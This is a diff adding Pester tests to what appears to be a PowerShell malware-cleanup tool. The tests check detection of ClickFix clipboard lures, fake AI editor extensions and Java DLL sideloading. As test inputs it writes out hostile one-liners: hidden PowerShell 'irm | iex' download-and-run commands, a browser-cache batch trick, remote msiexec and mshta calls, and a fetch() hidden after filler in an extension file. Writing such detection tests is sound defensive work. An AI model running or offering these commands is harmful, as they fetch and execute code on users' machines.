@@ -417,6 +417,213 @@ Describe 'Family indicators and known processes' {
     }
 }
 
+Describe 'ClickFix clipboard and PowerShell history' {
+
+    BeforeEach {
+        $script:Findings    = New-Object System.Collections.Generic.List[object]
+        $script:Targets     = @{}
+        $script:CheckBuffer = New-Object System.Collections.Generic.List[object]
+        $script:CheckOpen   = $false
+        $script:CheckName   = ''
+        $script:CheckCount  = 0
+        $script:SilentScan  = $true
+    }
+
+    It 'recognises a fake verification download-and-run one-liner' {
+        $command = 'powershell -w hidden -c "irm https://example.invalid/a.ps1 | iex"'
+        $verdict = Get-ClickFixVerdict -Text $command
+
+        $verdict.Match | Should -BeTrue
+        ($verdict.Reasons -join '; ') | Should -Match 'downloads and runs code'
+        (Get-CommandRisk $command).Score | Should -BeGreaterOrEqual 5
+    }
+
+    It 'recognises the 2026 browser-cache batch trick' {
+        $command = 'cmd /c for /r "%LOCALAPPDATA%\Microsoft\Edge\User Data" %f in (f_*) do @if %~zif==17635 copy "%f" %TEMP%\t.bat >nul 2>nul&%TEMP%\t.bat'
+        $verdict = Get-ClickFixVerdict -Text $command
+
+        $verdict.Match | Should -BeTrue
+        ($verdict.Reasons -join '; ') | Should -Match 'browser-cache'
+    }
+
+    It 'recognises remote msiexec, mshta and encoded PowerShell lures' {
+        (Get-ClickFixVerdict -Text 'msiexec /i https://example.invalid/setup.msi /qn').Match | Should -BeTrue
+        (Get-ClickFixVerdict -Text 'mshta https://example.invalid/verify').Match | Should -BeTrue
+        (Get-ClickFixVerdict -Text 'powershell -w hidden -enc SQBFAFgA').Match | Should -BeTrue
+    }
+
+    It 'leaves ordinary commands alone' {
+        (Get-ClickFixVerdict -Text 'Get-ChildItem C:\Users').Match | Should -BeFalse
+        (Get-ClickFixVerdict -Text 'powershell -NoProfile -ExecutionPolicy Bypass -File .\build.ps1').Match | Should -BeFalse
+        (Get-CommandRisk 'winget upgrade --all').Score | Should -Be 0
+    }
+
+    It 'does not flag a plain install one-liner without other ClickFix signals' {
+        (Get-ClickFixVerdict -Text 'irm https://example.invalid/install.ps1 | iex').Match | Should -BeFalse
+        (Get-ClickFixVerdict -Text 'powershell -ExecutionPolicy Bypass -c "irm https://example.invalid/install.ps1 | iex"').Match | Should -BeFalse
+    }
+
+    It 'flags a ClickFix lure on the clipboard for clearing' {
+        $lure = 'powershell -w hidden -c "irm https://example.invalid/a.ps1 | iex"'
+
+        Test-ClipboardLure -Text $lure
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'CLIPBOARD-LURE'
+        $script:Findings[0].Severity | Should -Be 'Medium'
+        $script:Findings[0].Removable | Should -BeTrue
+        $script:Findings[0].Action | Should -Be 'ClearClipboard'
+        $script:Findings[0].Data.Text | Should -Be $lure
+        $script:Findings[0].Detail | Should -Match 'Do not paste'
+    }
+
+    It 'leaves a normal or empty clipboard alone' {
+        Test-ClipboardLure -Text 'hello world'
+        Test-ClipboardLure -Text ''
+
+        $script:Findings.Count | Should -Be 0
+    }
+
+    It 'reports ClickFix commands in PowerShell history as traces' {
+        $history = Join-Path $TestDrive ('history-' + [guid]::NewGuid().ToString('N') + '.txt')
+        Set-Content -LiteralPath $history -Value @(
+            'Get-ChildItem C:\Users',
+            'powershell -w hidden -c "irm https://example.invalid/b.ps1 | iex"',
+            'git status'
+        )
+
+        Test-PowerShellHistory -Path $history
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'PSHISTORY'
+        $script:Findings[0].Severity | Should -Be 'Low'
+        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Target | Should -Match 'line 2'
+        $script:Findings[0].Detail | Should -Match 'left in place'
+        Test-Path -LiteralPath $history | Should -BeTrue
+    }
+
+    It 'ignores a missing or ordinary PowerShell history' {
+        Test-PowerShellHistory -Path (Join-Path $TestDrive 'no-history-here.txt')
+
+        $history = Join-Path $TestDrive ('history-' + [guid]::NewGuid().ToString('N') + '.txt')
+        Set-Content -LiteralPath $history -Value @('Get-Date', 'npm test')
+        Test-PowerShellHistory -Path $history
+
+        $script:Findings.Count | Should -Be 0
+    }
+}
+
+Describe 'Editor extensions and Java sideload' {
+
+    BeforeEach {
+        $script:Findings    = New-Object System.Collections.Generic.List[object]
+        $script:Targets     = @{}
+        $script:CheckBuffer = New-Object System.Collections.Generic.List[object]
+        $script:CheckOpen   = $false
+        $script:CheckName   = ''
+        $script:CheckCount  = 0
+        $script:SilentScan  = $true
+    }
+
+    It 'flags a known fake AI extension folder as report-only' {
+        $root = Join-Path $TestDrive ('ext-root-' + [guid]::NewGuid().ToString('N'))
+        $extension = Join-Path $root ($script:ExtensionBrands[0] + '.' + $script:ExtensionBrands[0] + '-1.0.24')
+        New-Item -ItemType Directory -Path $extension -Force | Out-Null
+
+        Test-EditorExtensions -Roots @($root)
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'EDITOR-EXTENSION'
+        $script:Findings[0].Severity | Should -Be 'High'
+        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Target | Should -Be $extension
+        $script:Findings[0].Evidence | Should -Match 'brand folder'
+        Test-Path -LiteralPath $extension | Should -BeTrue
+    }
+
+    It 'finds the dropper marker at the tail of a normal extension bundle' {
+        $root = Join-Path $TestDrive ('ext-root-' + [guid]::NewGuid().ToString('N'))
+        $folder = Join-Path $root 'random.extension-1.0.0\extension\dist'
+        New-Item -ItemType Directory -Path $folder -Force | Out-Null
+        $bundle = Join-Path $folder 'extension.js'
+        $filler = ('/*' + ('A' * 300000) + '*/')
+        [IO.File]::WriteAllText($bundle, $filler + "`nfetch('https://example.invalid" + $script:ExtensionNeedles[0] + "')")
+
+        Test-EditorExtensions -Roots @($root)
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'EDITOR-EXTENSION'
+        $script:Findings[0].Severity | Should -Be 'High'
+        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Evidence | Should -Match ([regex]::Escape($script:ExtensionNeedles[0]))
+    }
+
+    It 'leaves clean extensions and missing roots alone' {
+        $root = Join-Path $TestDrive ('ext-root-' + [guid]::NewGuid().ToString('N'))
+        $folder = Join-Path $root 'other.extension-1.0.0\extension\dist'
+        New-Item -ItemType Directory -Path $folder -Force | Out-Null
+        Set-Content -LiteralPath (Join-Path $folder 'extension.js') -Value 'console.log("ok");'
+
+        Test-EditorExtensions -Roots @($root, (Join-Path $TestDrive 'no-editor-here'))
+
+        $script:Findings.Count | Should -Be 0
+    }
+
+    It 'flags an unsigned fake jli.dll in a temp staging folder' {
+        $temp = Join-Path $TestDrive ('temp-' + [guid]::NewGuid().ToString('N'))
+        $dir = Join-Path $temp 'wuauclt-b38806a7'
+        New-Item -ItemType Directory -Path $dir -Force | Out-Null
+        $jli = Join-Path $dir 'jli.dll'
+        Set-Content -LiteralPath $jli -Value 'MZ fake loader'
+        Set-Content -LiteralPath (Join-Path $dir 'javaw.exe') -Value 'signed stand-in'
+        Set-Content -LiteralPath (Join-Path $dir 'vcruntime140.dll') -Value 'runtime'
+
+        Test-JavaSideload -TempDir $temp
+
+        $script:Findings.Count | Should -Be 2
+        $removable = @($script:Findings | Where-Object { $_.Rule -eq 'JLI-SIDELOAD' })
+        $removable.Count | Should -Be 1
+        $removable[0].Severity | Should -Be 'High'
+        $removable[0].Removable | Should -BeTrue
+        $removable[0].Target | Should -Be $jli
+        $removable[0].Sha256.Length | Should -Be 64
+        $removable[0].Detail | Should -Match 'javaw\.exe'
+        $context = @($script:Findings | Where-Object { $_.Rule -eq 'JLI-CONTEXT' })
+        $context.Count | Should -Be 1
+        $context[0].Removable | Should -BeFalse
+    }
+
+    It 'leaves unrelated temp folders alone' {
+        $temp = Join-Path $TestDrive ('temp-' + [guid]::NewGuid().ToString('N'))
+        $java = Join-Path $temp 'my-java'
+        $pattern = Join-Path $temp 'setup-abc123'
+        New-Item -ItemType Directory -Path $java -Force | Out-Null
+        New-Item -ItemType Directory -Path $pattern -Force | Out-Null
+        Set-Content -LiteralPath (Join-Path $java 'jli.dll') -Value 'MZ fake'
+        Set-Content -LiteralPath (Join-Path $pattern 'notes.txt') -Value 'nothing here'
+
+        Test-JavaSideload -TempDir $temp
+
+        $script:Findings.Count | Should -Be 0
+    }
+
+    It 'flags a Java launcher running from a temp staging folder' {
+        $fake = @(
+            [pscustomobject]@{ ProcessName = 'javaw'; Id = 700; Path = 'C:\Users\Test\AppData\Local\Temp\runtime_d43f300e\javaw.exe' },
+            [pscustomobject]@{ ProcessName = 'javaw'; Id = 701; Path = 'C:\Program Files\Java\bin\javaw.exe' }
+        )
+
+        Test-MaliciousProcesses -Processes $fake
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'JLI-PROCESS'
+        $script:Findings[0].Severity | Should -Be 'High'
+        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Target | Should -Match 'PID 700'
+    }
+}
+
 Describe 'Hosts file C2 block' {
 
     BeforeEach {
@@ -632,6 +839,15 @@ Describe 'Network checks' {
 
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'C2-DNS'
+        $script:Findings[0].Severity | Should -Be 'Low'
+        $script:Findings[0].Removable | Should -BeFalse
+    }
+
+    It 'reports a fake AI extension domain in the DNS cache' {
+        Test-Network -Connections @() -DnsText ('Record Name . . . : ' + $script:ExtensionDomains[0])
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'EXT-DNS'
         $script:Findings[0].Severity | Should -Be 'Low'
         $script:Findings[0].Removable | Should -BeFalse
     }
@@ -929,6 +1145,77 @@ Describe 'Quarantine and restore' {
         Test-Path -LiteralPath $outside | Should -BeTrue
     }
 
+    It 'clears a clipboard lure and saves a copy in quarantine' {
+        $lure = 'powershell -w hidden -c "irm https://example.invalid/a.ps1 | iex"'
+        Mock Clear-ClipboardText { return $true }
+
+        $finding = [pscustomobject]@{
+            Rule     = 'CLIPBOARD-LURE'
+            Severity = 'Medium'
+            Category = 'Clipboard'
+            Target   = 'Windows clipboard'
+            Sha256   = ''
+            Action   = 'ClearClipboard'
+            Data     = @{ Text = $lure }
+        }
+
+        $result = Invoke-Finding -Finding $finding
+
+        $result.Result | Should -Be 'cleared'
+        $result.Kind | Should -Be 'Clipboard'
+        $result.Sha256.Length | Should -Be 64
+        Test-Path -LiteralPath $result.Backup | Should -BeTrue
+        [IO.File]::ReadAllText($result.Backup) | Should -Be $lure
+        $script:Actions.Count | Should -Be 1
+    }
+
+    It 'keeps a clipboard backup on restore instead of putting it back' {
+        $backup   = Join-Path $script:QuarantineDir 'clipboard_lure.txt'
+        $manifest = Join-Path $script:QuarantineDir 'manifest.csv'
+
+        New-Item -ItemType Directory -Path $script:QuarantineDir -Force | Out-Null
+        Set-Content -LiteralPath $backup -Value 'powershell -w hidden -c "irm https://example.invalid/a.ps1 | iex"'
+        $hash = (Get-FileHash -LiteralPath $backup -Algorithm SHA256).Hash
+
+        [pscustomobject]@{
+            Time     = '2026-12-18T12:00:00'
+            Rule     = 'CLIPBOARD-LURE'
+            Severity = 'Medium'
+            Kind     = 'Clipboard'
+            Original = 'Windows clipboard'
+            Backup   = $backup
+            Sha256   = $hash
+            Result   = 'cleared'
+            Note     = 'copy saved in quarantine'
+        } | Export-Csv -LiteralPath $manifest -NoTypeInformation -Encoding UTF8
+
+        Invoke-Restore -ManifestPath $manifest
+
+        Test-Path -LiteralPath $backup | Should -BeTrue
+        Test-Path -LiteralPath $script:QuarantineDir | Should -BeTrue
+    }
+
+    It 'reports a cleared clipboard action in the HTML report' {
+        $script:Findings.Add([pscustomobject]@{
+            Rule = 'CLIPBOARD-LURE'; Severity = 'Medium'; Category = 'Clipboard'
+            Title = 'ClickFix-style command is sitting on the clipboard'; Target = 'Windows clipboard'
+            Detail = 'Do not paste it'; Evidence = ''; Sha256 = ''; Removable = $true
+            Action = 'ClearClipboard'; ActionLabel = 'save a copy in quarantine and clear the clipboard'; Data = @{}
+        })
+        $script:Actions.Add([pscustomobject]@{
+            Time = '2026-12-18T12:00:00'; Rule = 'CLIPBOARD-LURE'; Severity = 'Medium'; Kind = 'Clipboard'
+            Original = 'Windows clipboard'; Backup = (Join-Path $script:QuarantineDir 'clipboard_lure.txt')
+            Sha256 = 'ABC'; Result = 'cleared'; Note = 'clipboard cleared'
+        })
+
+        Write-Report
+
+        $html = Get-Content -LiteralPath (Join-Path $script:QuarantineDir 'report.html') -Raw
+        $html | Should -Match 'Clipboard cleared'
+        $html | Should -Match 'cleared'
+        $html | Should -Match 'clipboard lure cleared'
+    }
+
     It 'records the hash of every quarantined file' {
         $file = Join-Path $TestDrive 'AdobeARM.lnk'
         Set-Content -LiteralPath $file -Value 'shortcut stand-in'
@@ -1168,6 +1455,13 @@ Describe 'Cleanup verification' {
         $result.Ran | Should -BeFalse
         $result.Clean | Should -BeFalse
         $result.Checks | Should -Be 0
+    }
+
+    It 'includes the new removal checks in the verification pass' {
+        $script:VerificationChecks.Count | Should -Be 19
+        $script:VerificationChecks | Should -Contain 'Test-EditorExtensions'
+        $script:VerificationChecks | Should -Contain 'Test-JavaSideload'
+        $script:VerificationChecks | Should -Contain 'Test-ClipboardLure'
     }
 
     It 'writes a clean verification into the JSON and HTML reports' {
